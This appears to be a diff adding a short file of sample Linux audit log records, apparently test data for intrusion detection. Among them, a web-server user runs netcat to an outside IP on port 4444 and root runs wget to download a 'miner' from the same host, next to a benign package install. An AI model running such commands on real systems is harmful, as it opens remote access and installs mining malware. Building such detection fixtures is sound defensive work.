@@ -1,0 +1,7 @@
+type=SYSCALL msg=audit(1764022801.100:101): arch=c000003e syscall=59 success=yes ppid=1200 pid=1500 auid=1000 uid=33 gid=33 comm="sh" exe="/usr/bin/dash" key="exec"
+type=EXECVE msg=audit(1764022801.101:102): argc=3 a0="nc" a1="203.0.113.90" a2="4444"
+type=SYSCALL msg=audit(1764022820.200:103): arch=c000003e syscall=59 success=yes ppid=1500 pid=1501 auid=1000 uid=33 gid=33 comm="nc" exe="/usr/bin/nc.openbsd" key="exec"
+type=SYSCALL msg=audit(1764022900.300:104): arch=c000003e syscall=59 success=yes ppid=1 pid=1600 auid=0 uid=0 gid=0 comm="wget" exe="/usr/bin/wget" key="exec"
+type=EXECVE msg=audit(1764022900.301:105): argc=2 a0="wget" a1="http://203.0.113.90/miner"
+type=SYSCALL msg=audit(1764023000.400:106): arch=c000003e syscall=59 success=yes ppid=1 pid=1700 auid=0 uid=0 gid=0 comm="apt" exe="/usr/bin/apt" key="exec"
+type=EXECVE msg=audit(1764023000.401:107): argc=3 a0="apt" a1="install" a2="vim"
